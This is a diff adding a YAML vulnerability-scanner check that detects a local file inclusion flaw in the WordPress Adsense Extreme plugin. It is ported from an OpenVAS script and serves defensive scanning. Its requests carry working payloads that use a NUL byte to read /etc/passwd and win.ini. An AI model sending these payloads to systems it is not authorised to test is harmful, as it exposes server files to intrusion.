@@ -1,0 +1,170 @@
+# WordPress Adsense Extreme <= 1.0.3 — adsensextremeadminpage.php adsensextreme[lang] local file inclusion
+#
+# POST /wp-content/plugins/adsense-extreme/adsensextremeadminpage.php with adsensextreme[lang]=/<file>%00
+# includes the named file (the NUL byte cuts the appended suffix, PHP before 5.3.4), so any file the web
+# server user can read is printed.
+#
+# Detection (benign, read-only), per install folder (/wordpress, /wp, /blog, web root): the plugin script must
+# exist (not 404); then adsensextreme[lang]=/etc/passwd%00 (and /windows/win.ini%00 for Windows) must print the
+# file. A control request for an absent random file through the same parameter must not return a file
+# signature (fail-closed). QoD 75 (response analysis).
+#
+# Source: Greenbone/OpenVAS NASL 2011/gb_wordpress_49713.nasl (OID 1.3.6.1.4.1.25623.1.0.103264, GPL-2.0-only).
+# No CVE is assigned to this issue.
+uid: 577ecb68-f846-4973-86ec-ac3bebbd04f5
+name: "WordPress Adsense Extreme plugin adsensextreme[lang] local file inclusion"
+description: |
+  The Adsense Extreme plugin (1.0.3 and earlier) for WordPress includes the file named by the
+  adsensextreme[lang] parameter of adsensextremeadminpage.php without validation, and a trailing %00
+  truncates what the script appends, so any file the web server user can read is printed. Under /wordpress,
+  /wp, /blog and the web root, the check posts adsensextreme[lang]=/etc/passwd%00 (and /windows/win.ini%00 for
+  Windows servers) to /wp-content/plugins/adsense-extreme/adsensextremeadminpage.php. A root account line or
+  the win.ini sections in the reply confirm the inclusion. A control request for an absent random file through
+  the same parameter must not return a file signature, so a server that serves the same content on every
+  request is not reported. Nothing is written on the target.
+cves: []
+severity: high
+category: file-read
+confidence_base: 0.30
+tags: [wordpress, adsense-extreme, php, local-file-inclusion, lfi, unauthenticated]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.securityfocus.com/bid/49713"
+  # Greenbone/OpenVAS NASL: 2011/gb_wordpress_49713.nasl
+
+steps:
+  - id: init-hit-file
+    action: set_var
+    var_name: hit_file
+    var_value: ""
+    loop:
+      var: dir
+      over: ["/wordpress", "/wp", "/blog", ""]
+
+  - id: init-hit-text
+    action: set_var
+    var_name: hit_text
+    var_value: ""
+
+  - id: init-home
+    action: set_var
+    var_name: home
+    var_value: {status: 0, body: ""}
+
+  - id: init-passwd-r
+    action: set_var
+    var_name: passwd_r
+    var_value: {status: 0, body: ""}
+
+  - id: init-winini-r
+    action: set_var
+    var_name: winini_r
+    var_value: {status: 0, body: ""}
+
+  - id: init-ctrl-r
+    action: set_var
+    var_name: ctrl_r
+    var_value: {status: 0, body: ""}
+
+  - id: init-ctrl-hit
+    action: set_var
+    var_name: ctrl_hit
+    var_value: false
+
+  - id: gate-page
+    action: http_request
+    method: GET
+    path: "{{dir}}/wp-content/plugins/adsense-extreme/adsensextremeadminpage.php"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: home
+
+  - id: lfi-passwd
+    action: http_request
+    method: POST
+    path: "{{dir}}/wp-content/plugins/adsense-extreme/adsensextremeadminpage.php"
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+    body: "adsensextreme[lang]=/etc/passwd%00"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    condition: "home.status != 404 && home.status > 0"
+    store_as: passwd_r
+
+  - id: lfi-passwd-content
+    action: match
+    source: passwd_r.body
+    pattern: "(?m)(?:^|>)root:[^:\\r\\n]*:0:[01]:"
+    condition: "home.status != 404 && home.status > 0 && passwd_r.status == 200"
+    on_match:
+      set_vars:
+        hit_file: "etc/passwd"
+        hit_text: "a root account line of /etc/passwd"
+
+  - id: lfi-winini
+    action: http_request
+    method: POST
+    path: "{{dir}}/wp-content/plugins/adsense-extreme/adsensextremeadminpage.php"
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+    body: "adsensextreme[lang]=/windows/win.ini%00"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    condition: 'home.status != 404 && home.status > 0 && hit_file == ""'
+    store_as: winini_r
+
+  - id: lfi-winini-content
+    action: match
+    source: winini_r.body
+    pattern: "(?i)(; for 16-bit app support|\\[fonts\\])"
+    condition: 'home.status != 404 && home.status > 0 && hit_file == "" && winini_r.status == 200'
+    on_match:
+      set_vars:
+        hit_file: "windows/win.ini"
+        hit_text: "the sections of windows/win.ini"
+
+  - id: control
+    action: http_request
+    method: POST
+    path: "{{dir}}/wp-content/plugins/adsense-extreme/adsensextremeadminpage.php"
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+    body: "adsensextreme[lang]=/noctis-absent-{{oob_token}}/{{hit_file}}%00"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    condition: 'hit_file != ""'
+    store_as: ctrl_r
+
+  - id: control-content
+    action: match
+    source: ctrl_r.body
+    pattern: "(?i)((?m:(?:^|>)root:[^:\\r\\n]*:0:[01]:)|; for 16-bit app support|\\[fonts\\])"
+    condition: 'hit_file != ""'
+    on_match:
+      set_vars:
+        ctrl_hit: true
+
+  - id: report
+    action: match
+    source: hit_file
+    pattern: "^.+$"
+    condition: 'hit_file != "" && ctrl_r.status > 0 && ctrl_hit == false'
+    on_match:
+      finding:
+        title: "WordPress Adsense Extreme plugin adsensextreme[lang] local file inclusion"
+        description: "The adsensextreme[lang] parameter of adsensextremeadminpage.php is included without validation: adsensextreme[lang]=/{{hit_file}}%00 printed {{hit_text}}, while a request for an absent file did not. Any file the web server user can read, and PHP code it holds, can be reached."
+        remediation: "Update or remove the Adsense Extreme plugin, and run PHP 5.3.4 or later so that NUL bytes in paths are rejected."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "POST {{dir}}/wp-content/plugins/adsense-extreme/adsensextremeadminpage.php with adsensextreme[lang]=/{{hit_file}}%00 returned {{hit_text}}; the control request for an absent file did not"
+      stop: true
